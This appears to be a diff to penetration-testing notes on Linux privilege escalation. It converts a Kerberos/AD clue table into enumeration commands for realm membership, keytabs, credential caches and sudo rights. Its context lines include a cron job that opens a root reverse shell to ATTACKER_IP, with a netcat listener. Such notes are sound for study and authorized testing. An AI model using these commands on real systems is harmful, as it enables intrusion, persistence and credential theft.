@@ -603,7 +603,7 @@ echo '* * * * * root bash -c "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1"' >> /et
 # start `nc -lvnp 4444` on the attacker first, then wait up to a minute
 ```
 
-> **If your job never fires:** some cron builds (e.g. Debian's) **refuse files** that aren't root-owned or that are group/world-writable — a file _you_ create in `/etc/cron.d/` will be owned by you and silently ignored. Appending to an existing root-owned file works better; failing that, use 4b.
+> **If your job never fires:** some cron builds (e.g. Debian's) **refuse files** that aren't root-owned or that are group/world-writable — a file _you_ create in `/etc/cron.d/` will be owned by you and silently ignored. Appending to an existing root-owned file works better; failing that, use B.
 
 ##### B — Hijack an existing job — writable script
 
@@ -877,14 +877,54 @@ Every hit → creds table. For recovered passwords, try `su`, SSH, `sudo -l` and
 
 > **When:** you find a domain identity in your user/group output, a Kerberos cache in the environment, or a service script referencing a keytab. A Linux machine does not need to be domain-joined to use Kerberos.
 
-|Clue|What it means|Next step|
-|---|---|---|
-|`realm list` shows `configured: kerberos-member`, or SSSD / winbind is running.|Possible AD integration; check the realm and allowed logins|[[0.7 cred_harvesting#Step 1 — Confirm Kerberos and AD integration\|Confirm integration]]|
-|`/etc/krb5.keytab`, `.keytab`, `.kt`, or `kinit -k -t` in a script|Long-term keys for a user, service or machine identity|[[0.7 cred_harvesting#Step 2 — Find keytabs and credential caches\|Find credential files]]|
-|`KRB5CCNAME` or a `krb5cc_…` file|Kerberos credentials with a limited lifetime|[[0.7 cred_harvesting#Step 5 — Inspect and select a file-based cache\|Check the cache]]|
-|Domain user or group with local sudo rights|A possible local escalation path if you can authenticate as that identity|Re-run [[#3.2 Sudo\|§3.2 Sudo]] under that identity|
-|Already root?|Protected credential files may now be accessible; this is credential harvesting, not local privesc|Revisit them → [[0.7 cred_harvesting#7. Linux Kerberos — Pass-the-Ticket from Linux\|§7 Linux Kerberos]]|
+**Check for AD integration**
 
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# Check whether the machine is joined to a Kerberos realm
+realm list
+# Check whether SSSD or winbind is running
+ps -eo comm | grep -E '^(sssd|winbindd)$'
+```
+
+- `configured: kerberos-member` → check the realm and allowed logins in the output.
+- SSSD or winbind running → possible AD integration.
+- No output does not rule out Kerberos usage.
+
+**Check for keytabs**
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# Check whether the standard keytab exists and inspect its permissions
+ls -l /etc/krb5.keytab
+```
+
+- Look for `.keytab` or `.kt` files, or `kinit -k -t` in service scripts.
+- A keytab contains long-term keys for a user, service or machine identity.
+- Try as your current user first → [[0.7 cred_harvesting#7. Linux Kerberos — Pass-the-Ticket from Linux|0.7 §7]].
+
+**Check for a Kerberos credential cache**
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# Check the cache location configured for your session
+printenv KRB5CCNAME
+```
+
+- A configured cache location or a `krb5cc_…` file indicates possible Kerberos credentials with a limited lifetime.
+- No output does not rule out a cache.
+- Check the cache → [[0.7 cred_harvesting#7. Linux Kerberos — Pass-the-Ticket from Linux|0.7 §7]].
+
+**Check local privileges**
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# Check your current identity and group memberships
+id
+```
+
+- A domain user or group with local sudo rights → possible local escalation path if you can authenticate as that identity. Re-run §3.2 Sudo under that identity.
+- Already root? Protected credential files may now be accessible. Revisit them → [[0.7 cred_harvesting#7. Linux Kerberos — Pass-the-Ticket from Linux|0.7 §7]]. This is credential harvesting, not local privesc.
 - **Try as the current user first:** check readable credential files before escalating. A service identity may have a different set of local permissions.
 - **Local escalation:** a usable keytab or cache is not root by itself. Check whether the identity can log in locally and whether its actual sudo rules grant higher privileges. AD group membership alone does not guarantee Linux sudo rights.
 
